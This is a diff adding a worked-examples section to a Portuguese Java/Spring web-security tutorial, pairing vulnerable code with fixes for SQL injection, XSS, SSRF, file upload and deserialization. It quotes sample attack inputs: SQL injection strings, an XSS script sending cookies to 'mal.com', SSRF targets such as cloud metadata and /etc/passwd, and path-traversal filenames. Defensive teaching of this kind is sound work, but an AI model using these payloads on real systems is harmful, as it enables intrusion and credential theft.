@@ -272,6 +272,188 @@ mvn versions:display-dependency-updates</code></pre></div>
 </tbody>
 </table></div>
 <p>Pratique <strong>apenas</strong> em ambientes seus ou criados para isso. Atacar sistemas de terceiros sem autorização é crime.</p>
+<h2 id="mais-exemplos-na-pratica">Mais exemplos na prática<a class="anchor" href="#mais-exemplos-na-pratica" aria-label="Link para esta seção">#</a></h2>
+<h3 id="injecao-de-sql-do-ataque-a-correcao">Injeção de SQL, do ataque à correção<a class="anchor" href="#injecao-de-sql-do-ataque-a-correcao" aria-label="Link para esta seção">#</a></h3>
+<div class="code" data-lang="java"><div class="code-head"><span class="code-lang">java</span><button class="copy" type="button" aria-label="Copiar código">Copiar</button></div><pre><code class="hljs language-java"><span class="hljs-comment">// VULNERÁVEL</span>
+<span class="hljs-meta">@Query(value = &quot;select * from usuario where email = &#x27;&quot; + &quot;#{#email}&quot; + &quot;&#x27;&quot;, nativeQuery = true)</span>
+<span class="hljs-type">List</span>&lt;Usuario&gt; <span class="hljs-title function_">buscar</span><span class="hljs-params">(String email)</span>;
+
+<span class="hljs-type">String</span> <span class="hljs-variable">sql</span> <span class="hljs-operator">=</span> <span class="hljs-string">&quot;select * from produto where nome like &#x27;%&quot;</span> + termo + <span class="hljs-string">&quot;%&#x27;&quot;</span>;
+jdbcTemplate.queryForList(sql);</code></pre></div>
+<div class="code" data-lang="texto"><div class="code-head"><span class="code-lang">texto</span><button class="copy" type="button" aria-label="Copiar código">Copiar</button></div><pre><code class="hljs language-text">termo = ' union select senha_hash, email, null, null from usuario --
+termo = '; drop table pedido; --
+email = ' or '1'='1</code></pre></div>
+<div class="code" data-lang="java"><div class="code-head"><span class="code-lang">java</span><button class="copy" type="button" aria-label="Copiar código">Copiar</button></div><pre><code class="hljs language-java"><span class="hljs-comment">// SEGURO: parâmetros (o banco nunca interpreta o valor como comando)</span>
+jdbc.sql(<span class="hljs-string">&quot;select id, nome from produto where nome like :termo&quot;</span>)
+    .param(<span class="hljs-string">&quot;termo&quot;</span>, <span class="hljs-string">&quot;%&quot;</span> + termo + <span class="hljs-string">&quot;%&quot;</span>)
+    .query(Produto.class).list();
+
+<span class="hljs-meta">@Query(&quot;select u from Usuario u where lower(u.email) = lower(:email)&quot;)</span>
+<span class="hljs-type">Optional</span>&lt;Usuario&gt; <span class="hljs-title function_">buscar</span><span class="hljs-params">(<span class="hljs-meta">@Param(&quot;email&quot;)</span> String email)</span>;</code></pre></div>
+<div class="code" data-lang="java"><div class="code-head"><span class="code-lang">java</span><button class="copy" type="button" aria-label="Copiar código">Copiar</button></div><pre><code class="hljs language-java"><span class="hljs-comment">// o que parâmetros NÃO resolvem: nome de coluna e direção de ordenação</span>
+<span class="hljs-keyword">private</span> <span class="hljs-keyword">static</span> <span class="hljs-keyword">final</span> <span class="hljs-type">Set</span>&lt;String&gt; <span class="hljs-variable">ORDENAVEIS</span> <span class="hljs-operator">=</span> Set.of(<span class="hljs-string">&quot;nome&quot;</span>, <span class="hljs-string">&quot;preco&quot;</span>, <span class="hljs-string">&quot;criadoEm&quot;</span>);
+
+<span class="hljs-type">Sort</span> <span class="hljs-title function_">ordenacaoSegura</span><span class="hljs-params">(String campo, String direcao)</span> {
+    <span class="hljs-keyword">if</span> (!ORDENAVEIS.contains(campo)) <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">IllegalArgumentException</span>(<span class="hljs-string">&quot;campo inválido&quot;</span>);
+    Sort.<span class="hljs-type">Direction</span> <span class="hljs-variable">d</span> <span class="hljs-operator">=</span> <span class="hljs-string">&quot;desc&quot;</span>.equalsIgnoreCase(direcao) ? Sort.Direction.DESC : Sort.Direction.ASC;
+    <span class="hljs-keyword">return</span> Sort.by(d, campo);
+}</code></pre></div>
+<h3 id="xss-o-que-o-back-end-pode-fazer">XSS: o que o back-end pode fazer<a class="anchor" href="#xss-o-que-o-back-end-pode-fazer" aria-label="Link para esta seção">#</a></h3>
+<div class="code" data-lang="java"><div class="code-head"><span class="code-lang">java</span><button class="copy" type="button" aria-label="Copiar código">Copiar</button></div><pre><code class="hljs language-java"><span class="hljs-comment">// API JSON: devolva JSON de verdade, não HTML</span>
+<span class="hljs-meta">@GetMapping(value = &quot;/api/comentarios&quot;, produces = MediaType.APPLICATION_JSON_VALUE)</span>
+<span class="hljs-type">List</span>&lt;ComentarioDto&gt; <span class="hljs-title function_">listar</span><span class="hljs-params">()</span> { <span class="hljs-comment">/* … */</span> }</code></pre></div>
+<div class="code" data-lang="java"><div class="code-head"><span class="code-lang">java</span><button class="copy" type="button" aria-label="Copiar código">Copiar</button></div><pre><code class="hljs language-java"><span class="hljs-comment">// se precisa ACEITAR HTML (editor de texto rico), sanitize na entrada</span>
+<span class="hljs-comment">// dependência: org.owasp.html:owasp-java-html-sanitizer</span>
+<span class="hljs-keyword">private</span> <span class="hljs-keyword">static</span> <span class="hljs-keyword">final</span> <span class="hljs-type">PolicyFactory</span> <span class="hljs-variable">POLITICA</span> <span class="hljs-operator">=</span> Sanitizers.FORMATTING
+    .and(Sanitizers.LINKS).and(Sanitizers.BLOCKS);
+
+<span class="hljs-type">String</span> <span class="hljs-title function_">limpar</span><span class="hljs-params">(String htmlDoUsuario)</span> { <span class="hljs-keyword">return</span> POLITICA.sanitize(htmlDoUsuario); }</code></pre></div>
+<div class="code" data-lang="texto"><div class="code-head"><span class="code-lang">texto</span><button class="copy" type="button" aria-label="Copiar código">Copiar</button></div><pre><code class="hljs language-text">Entrada: &lt;p onclick=&quot;roubar()&quot;&gt;Oi &lt;script&gt;fetch('//mal.com?c='+document.cookie)&lt;/script&gt;&lt;/p&gt;
+Saída:   &lt;p&gt;Oi &lt;/p&gt;</code></pre></div>
+<div class="code" data-lang="java"><div class="code-head"><span class="code-lang">java</span><button class="copy" type="button" aria-label="Copiar código">Copiar</button></div><pre><code class="hljs language-java"><span class="hljs-comment">// CSP restritiva na API (tópico 10) e cookies HttpOnly completam a defesa</span>
+http.headers(h -&gt; h.contentSecurityPolicy(c -&gt; c.policyDirectives(<span class="hljs-string">&quot;default-src &#x27;none&#x27;&quot;</span>)));</code></pre></div>
+<h3 id="ssrf-validando-urls-informadas-pelo-usuario">SSRF: validando URLs informadas pelo usuário<a class="anchor" href="#ssrf-validando-urls-informadas-pelo-usuario" aria-label="Link para esta seção">#</a></h3>
+<div class="code" data-lang="java"><div class="code-head"><span class="code-lang">java</span><button class="copy" type="button" aria-label="Copiar código">Copiar</button></div><pre><code class="hljs language-java"><span class="hljs-meta">@Service</span>
+<span class="hljs-keyword">class</span> <span class="hljs-title class_">BuscadorDeImagem</span> {
+
+    <span class="hljs-keyword">private</span> <span class="hljs-keyword">static</span> <span class="hljs-keyword">final</span> <span class="hljs-type">Set</span>&lt;String&gt; <span class="hljs-variable">HOSTS</span> <span class="hljs-operator">=</span> Set.of(<span class="hljs-string">&quot;cdn.loja.com&quot;</span>, <span class="hljs-string">&quot;images.parceiro.com&quot;</span>);
+
+    <span class="hljs-type">byte</span>[] <span class="hljs-title function_">baixar</span><span class="hljs-params">(String urlInformada)</span> {
+        <span class="hljs-type">URI</span> <span class="hljs-variable">uri</span> <span class="hljs-operator">=</span> URI.create(urlInformada);
+        validar(uri);
+        <span class="hljs-keyword">return</span> RestClient.create().get().uri(uri)
+            .retrieve().body(<span class="hljs-type">byte</span>[].class);
+    }
+
+    <span class="hljs-keyword">private</span> <span class="hljs-type">void</span> <span class="hljs-title function_">validar</span><span class="hljs-params">(URI uri)</span> {
+        <span class="hljs-keyword">if</span> (!<span class="hljs-string">&quot;https&quot;</span>.equals(uri.getScheme())) <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">EntradaInvalida</span>(<span class="hljs-string">&quot;apenas https&quot;</span>);
+        <span class="hljs-keyword">if</span> (!HOSTS.contains(uri.getHost()))   <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">EntradaInvalida</span>(<span class="hljs-string">&quot;host não permitido&quot;</span>);
+        <span class="hljs-keyword">try</span> {
+            <span class="hljs-keyword">for</span> (InetAddress ip : InetAddress.getAllByName(uri.getHost())) {
+                <span class="hljs-keyword">if</span> (ip.isLoopbackAddress() || ip.isAnyLocalAddress()
+                    || ip.isSiteLocalAddress() || ip.isLinkLocalAddress()) {
+                    <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">EntradaInvalida</span>(<span class="hljs-string">&quot;destino interno&quot;</span>);     <span class="hljs-comment">// bloqueia 127.x, 10.x, 169.254.x</span>
+                }
+            }
+        } <span class="hljs-keyword">catch</span> (UnknownHostException e) { <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">EntradaInvalida</span>(<span class="hljs-string">&quot;host inválido&quot;</span>); }
+    }
+}</code></pre></div>
+<div class="code" data-lang="texto"><div class="code-head"><span class="code-lang">texto</span><button class="copy" type="button" aria-label="Copiar código">Copiar</button></div><pre><code class="hljs language-text">Alvos clássicos de SSRF:
+http://169.254.169.254/latest/meta-data/        credenciais da nuvem
+http://localhost:8080/actuator/env              configuração interna
+http://10.0.0.5:5432/                           banco na rede privada
+file:///etc/passwd                              arquivo local</code></pre></div>
+<p>Também desative redirecionamentos automáticos (ou revalide a cada salto) e aplique timeout.</p>
+<h3 id="upload-de-arquivos">Upload de arquivos<a class="anchor" href="#upload-de-arquivos" aria-label="Link para esta seção">#</a></h3>
+<div class="code" data-lang="java"><div class="code-head"><span class="code-lang">java</span><button class="copy" type="button" aria-label="Copiar código">Copiar</button></div><pre><code class="hljs language-java"><span class="hljs-meta">@PostMapping(value = &quot;/api/arquivos&quot;, consumes = MediaType.MULTIPART_FORM_DATA_VALUE)</span>
+<span class="hljs-type">ArquivoDto</span> <span class="hljs-title function_">enviar</span><span class="hljs-params">(<span class="hljs-meta">@RequestPart</span> MultipartFile arquivo)</span> <span class="hljs-keyword">throws</span> IOException {
+
+    <span class="hljs-keyword">if</span> (arquivo.isEmpty() || arquivo.getSize() &gt; <span class="hljs-number">5</span> * <span class="hljs-number">1024</span> * <span class="hljs-number">1024</span>) <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">EntradaInvalida</span>(<span class="hljs-string">&quot;tamanho&quot;</span>);
+
+    <span class="hljs-comment">// 1) valide o conteúdo REAL, não a extensão nem o content-type enviado</span>
+    <span class="hljs-type">String</span> <span class="hljs-variable">tipo</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">Tika</span>().detect(arquivo.getInputStream());
+    <span class="hljs-keyword">if</span> (!Set.of(<span class="hljs-string">&quot;image/png&quot;</span>, <span class="hljs-string">&quot;image/jpeg&quot;</span>, <span class="hljs-string">&quot;application/pdf&quot;</span>).contains(tipo)) {
+        <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">EntradaInvalida</span>(<span class="hljs-string">&quot;tipo não permitido: &quot;</span> + tipo);
+    }
+
+    <span class="hljs-comment">// 2) gere o nome você mesmo; nunca use o nome enviado</span>
+    <span class="hljs-type">String</span> <span class="hljs-variable">nome</span> <span class="hljs-operator">=</span> UUID.randomUUID() + extensaoDe(tipo);
+
+    <span class="hljs-comment">// 3) grave fora do diretório servido, conferindo o caminho final</span>
+    <span class="hljs-type">Path</span> <span class="hljs-variable">destino</span> <span class="hljs-operator">=</span> pastaBase.resolve(nome).normalize();
+    <span class="hljs-keyword">if</span> (!destino.startsWith(pastaBase)) <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">SecurityException</span>(<span class="hljs-string">&quot;caminho inválido&quot;</span>);
+
+    arquivo.transferTo(destino);
+    <span class="hljs-keyword">return</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">ArquivoDto</span>(nome, tipo, arquivo.getSize());
+}</code></pre></div>
+<div class="code" data-lang="texto"><div class="code-head"><span class="code-lang">texto</span><button class="copy" type="button" aria-label="Copiar código">Copiar</button></div><pre><code class="hljs language-text">Nomes de arquivo maliciosos:
+../../../../etc/cron.d/backdoor
+..\..\windows\system32\drivers\etc\hosts
+shell.jsp%00.png</code></pre></div>
+<h3 id="desserializacao-e-tipagem-polimorfica">Desserialização e tipagem polimórfica<a class="anchor" href="#desserializacao-e-tipagem-polimorfica" aria-label="Link para esta seção">#</a></h3>
+<div class="code" data-lang="java"><div class="code-head"><span class="code-lang">java</span><button class="copy" type="button" aria-label="Copiar código">Copiar</button></div><pre><code class="hljs language-java"><span class="hljs-comment">// PERIGOSO: permite ao atacante escolher a classe a ser instanciada</span>
+mapper.activateDefaultTyping(LaissezFaireSubTypeValidator.instance, DefaultTyping.NON_FINAL);
+
+<span class="hljs-comment">// SEGURO: tipos fechados e declarados</span>
+<span class="hljs-meta">@JsonTypeInfo(use = JsonTypeInfo.Id.NAME, property = &quot;tipo&quot;)</span>
+<span class="hljs-meta">@JsonSubTypes({
+    @JsonSubTypes.Type(value = PagamentoPix.class,    name = &quot;PIX&quot;),
+    @JsonSubTypes.Type(value = PagamentoCartao.class, name = &quot;CARTAO&quot;)
+})</span>
+<span class="hljs-keyword">sealed</span> <span class="hljs-keyword">interface</span> <span class="hljs-title class_">PagamentoRequest</span> <span class="hljs-keyword">permits</span> PagamentoPix, PagamentoCartao {}</code></pre></div>
+<p>Nunca use <code>ObjectInputStream</code> com dados vindos de fora.</p>
+<h3 id="verificando-dependencias-e-imagem">Verificando dependências e imagem<a class="anchor" href="#verificando-dependencias-e-imagem" aria-label="Link para esta seção">#</a></h3>
+<div class="code" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="copy" type="button" aria-label="Copiar código">Copiar</button></div><pre><code class="hljs language-bash">./mvnw org.owasp:dependency-check-maven:check          <span class="hljs-comment"># relatório em target/dependency-check-report.html</span>
+./mvnw versions:display-dependency-updates
+trivy image loja:1.0                                   <span class="hljs-comment"># vulnerabilidades da imagem Docker</span>
+docker scout cves loja:1.0</code></pre></div>
+<div class="code" data-lang="yaml"><div class="code-head"><span class="code-lang">yaml</span><button class="copy" type="button" aria-label="Copiar código">Copiar</button></div><pre><code class="hljs language-yaml"><span class="hljs-comment"># .github/dependabot.yml</span>
+<span class="hljs-attr">version:</span> <span class="hljs-number">2</span>
+<span class="hljs-attr">updates:</span>
+  <span class="hljs-bullet">-</span> <span class="hljs-attr">package-ecosystem:</span> <span class="hljs-string">maven</span>
+    <span class="hljs-attr">directory:</span> <span class="hljs-string">&quot;/&quot;</span>
+    <span class="hljs-attr">schedule:</span> { <span class="hljs-attr">interval:</span> <span class="hljs-string">weekly</span> }
+    <span class="hljs-attr">open-pull-requests-limit:</span> <span class="hljs-number">5</span>
+  <span class="hljs-bullet">-</span> <span class="hljs-attr">package-ecosystem:</span> <span class="hljs-string">docker</span>
+    <span class="hljs-attr">directory:</span> <span class="hljs-string">&quot;/&quot;</span>
+    <span class="hljs-attr">schedule:</span> { <span class="hljs-attr">interval:</span> <span class="hljs-string">weekly</span> }</code></pre></div>
+<h3 id="praticando-com-aplicacoes-vulneraveis">Praticando com aplicações vulneráveis<a class="anchor" href="#praticando-com-aplicacoes-vulneraveis" aria-label="Link para esta seção">#</a></h3>
+<div class="code" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="copy" type="button" aria-label="Copiar código">Copiar</button></div><pre><code class="hljs language-bash">docker run <span class="hljs-attr">--rm</span> <span class="hljs-attr">-p</span> 3000:3000 bkimminich/juice-shop          <span class="hljs-comment"># OWASP Juice Shop</span>
+docker run <span class="hljs-attr">--rm</span> <span class="hljs-attr">-p</span> 8080:8080 webgoat/webgoat                <span class="hljs-comment"># OWASP WebGoat (Java/Spring)</span>
+docker run <span class="hljs-attr">--rm</span> <span class="hljs-attr">-t</span> ghcr.io/zaproxy/zaproxy zap-baseline.py <span class="hljs-attr">-t</span> http://host.docker.internal:8080</code></pre></div>
+<p>Use <strong>somente</strong> em ambientes seus. Testar sistemas de terceiros sem autorização é crime.</p>
+<h3 id="stride-aplicado-ao-login-desta-fase">STRIDE aplicado ao login desta fase<a class="anchor" href="#stride-aplicado-ao-login-desta-fase" aria-label="Link para esta seção">#</a></h3>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Ameaça</th>
+<th>No fluxo de login</th>
+<th>Defesa adotada</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>S</strong>poofing</td>
+<td>Fingir ser outro usuário</td>
+<td>Senha com BCrypt, MFA, token assinado</td>
+</tr>
+<tr>
+<td><strong>T</strong>ampering</td>
+<td>Alterar o papel dentro do JWT</td>
+<td>Assinatura verificada; algoritmo fixo</td>
+</tr>
+<tr>
+<td><strong>R</strong>epudiation</td>
+<td>&quot;Não fui eu que cancelei&quot;</td>
+<td>Log de auditoria com autor, ação e horário</td>
+</tr>
+<tr>
+<td><strong>I</strong>nformation disclosure</td>
+<td>Descobrir quem tem conta</td>
+<td>Mensagens uniformes; erros sem detalhe</td>
+</tr>
+<tr>
+<td><strong>D</strong>enial of service</td>
+<td>Força bruta e flood no login</td>
+<td>Rate limit, atraso progressivo, timeouts</td>
+</tr>
+<tr>
+<td><strong>E</strong>levation of privilege</td>
+<td>Virar admin pelo cadastro</td>
+<td>DTO fechado; papel definido no servidor</td>
+</tr>
+</tbody>
+</table></div>
+<h3 id="revisao-final-em-forma-de-perguntas">Revisão final, em forma de perguntas<a class="anchor" href="#revisao-final-em-forma-de-perguntas" aria-label="Link para esta seção">#</a></h3>
+<div class="code" data-lang="texto"><div class="code-head"><span class="code-lang">texto</span><button class="copy" type="button" aria-label="Copiar código">Copiar</button></div><pre><code class="hljs language-text">1. Toda rota que altera estado exige autenticação E autorização?
+2. Todo acesso a um objeto por id verifica o DONO, não só o papel?
+3. Alguma consulta concatena string vinda do usuário?
+4. Algum erro devolve stack trace, SQL ou nome de classe?
+5. Existe limite de tentativas no login e nas rotas caras?
+6. Todos os segredos estão fora do repositório?
+7. As dependências foram atualizadas no último mês?
+8. Existe teste automatizado que PROVA cada negativa (401, 403, 404)?</code></pre></div>
+<hr>
 <section class="box pitfall">
 <h2 id="erros-comuns">Erros comuns<a class="anchor" href="#erros-comuns" aria-label="Link para esta seção">#</a></h2>
 <ul>
@@ -296,7 +478,7 @@ mvn versions:display-dependency-updates</code></pre></div>
 <nav class="pager" aria-label="Navegação entre páginas"><a class="prev" href="../fase-6/10-seguranca-de-apis.html"><span>Anterior</span><strong>10. Segurança de APIs</strong></a><a class="next" href="../fase-6/projeto-integrador.html"><span>Próxima</span><strong>Projeto integrador</strong></a></nav>
     </article>
   </main>
-  <aside class="toc" aria-label="Nesta página"><div class="toc-in"><p class="toc-title">Nesta página</p><ul><li class="l2"><a href="#owasp-top-10-web-visao-geral">OWASP Top 10 (web): visão geral</a></li><li class="l2"><a href="#1-injecao-de-sql-e-como-o-jpa-ajuda">1. Injeção de SQL (e como o JPA ajuda)</a></li><li class="l2"><a href="#2-xss-cross-site-scripting">2. XSS (Cross-Site Scripting)</a></li><li class="l2"><a href="#3-broken-object-level-authorization-bola-idor">3. Broken Object Level Authorization (BOLA / IDOR)</a></li><li class="l2"><a href="#4-broken-function-level-authorization">4. Broken Function Level Authorization</a></li><li class="l2"><a href="#5-mass-assignment-e-exposicao-excessiva-de-dados">5. Mass Assignment e exposição excessiva de dados</a></li><li class="l2"><a href="#6-falhas-de-autenticacao">6. Falhas de autenticação</a></li><li class="l2"><a href="#7-misconfiguracao">7. Misconfiguração</a></li><li class="l2"><a href="#8-componentes-vulneraveis">8. Componentes vulneráveis</a></li><li class="l2"><a href="#9-ssrf-server-side-request-forgery">9. SSRF (Server-Side Request Forgery)</a></li><li class="l2"><a href="#10-consumo-irrestrito-de-recursos">10. Consumo irrestrito de recursos</a></li><li class="l2"><a href="#11-desserializacao-insegura">11. Desserialização insegura</a></li><li class="l2"><a href="#12-upload-de-arquivos">12. Upload de arquivos</a></li><li class="l2"><a href="#modelagem-de-ameacas-stride">Modelagem de ameaças (STRIDE)</a></li><li class="l2"><a href="#ferramentas-para-praticar">Ferramentas para praticar</a></li><li class="l2"><a href="#erros-comuns">Erros comuns</a></li><li class="l2"><a href="#exercicios">Exercícios</a></li></ul></div></aside>
+  <aside class="toc" aria-label="Nesta página"><div class="toc-in"><p class="toc-title">Nesta página</p><ul><li class="l2"><a href="#owasp-top-10-web-visao-geral">OWASP Top 10 (web): visão geral</a></li><li class="l2"><a href="#1-injecao-de-sql-e-como-o-jpa-ajuda">1. Injeção de SQL (e como o JPA ajuda)</a></li><li class="l2"><a href="#2-xss-cross-site-scripting">2. XSS (Cross-Site Scripting)</a></li><li class="l2"><a href="#3-broken-object-level-authorization-bola-idor">3. Broken Object Level Authorization (BOLA / IDOR)</a></li><li class="l2"><a href="#4-broken-function-level-authorization">4. Broken Function Level Authorization</a></li><li class="l2"><a href="#5-mass-assignment-e-exposicao-excessiva-de-dados">5. Mass Assignment e exposição excessiva de dados</a></li><li class="l2"><a href="#6-falhas-de-autenticacao">6. Falhas de autenticação</a></li><li class="l2"><a href="#7-misconfiguracao">7. Misconfiguração</a></li><li class="l2"><a href="#8-componentes-vulneraveis">8. Componentes vulneráveis</a></li><li class="l2"><a href="#9-ssrf-server-side-request-forgery">9. SSRF (Server-Side Request Forgery)</a></li><li class="l2"><a href="#10-consumo-irrestrito-de-recursos">10. Consumo irrestrito de recursos</a></li><li class="l2"><a href="#11-desserializacao-insegura">11. Desserialização insegura</a></li><li class="l2"><a href="#12-upload-de-arquivos">12. Upload de arquivos</a></li><li class="l2"><a href="#modelagem-de-ameacas-stride">Modelagem de ameaças (STRIDE)</a></li><li class="l2"><a href="#ferramentas-para-praticar">Ferramentas para praticar</a></li><li class="l2"><a href="#mais-exemplos-na-pratica">Mais exemplos na prática</a></li><li class="l3"><a href="#injecao-de-sql-do-ataque-a-correcao">Injeção de SQL, do ataque à correção</a></li><li class="l3"><a href="#xss-o-que-o-back-end-pode-fazer">XSS: o que o back-end pode fazer</a></li><li class="l3"><a href="#ssrf-validando-urls-informadas-pelo-usuario">SSRF: validando URLs informadas pelo usuário</a></li><li class="l3"><a href="#upload-de-arquivos">Upload de arquivos</a></li><li class="l3"><a href="#desserializacao-e-tipagem-polimorfica">Desserialização e tipagem polimórfica</a></li><li class="l3"><a href="#verificando-dependencias-e-imagem">Verificando dependências e imagem</a></li><li class="l3"><a href="#praticando-com-aplicacoes-vulneraveis">Praticando com aplicações vulneráveis</a></li><li class="l3"><a href="#stride-aplicado-ao-login-desta-fase">STRIDE aplicado ao login desta fase</a></li><li class="l3"><a href="#revisao-final-em-forma-de-perguntas">Revisão final, em forma de perguntas</a></li><li class="l2"><a href="#erros-comuns">Erros comuns</a></li><li class="l2"><a href="#exercicios">Exercícios</a></li></ul></div></aside>
 </div>
 <div class="search-modal" hidden role="dialog" aria-modal="true" aria-label="Buscar na documentação">
   <div class="sm-box">
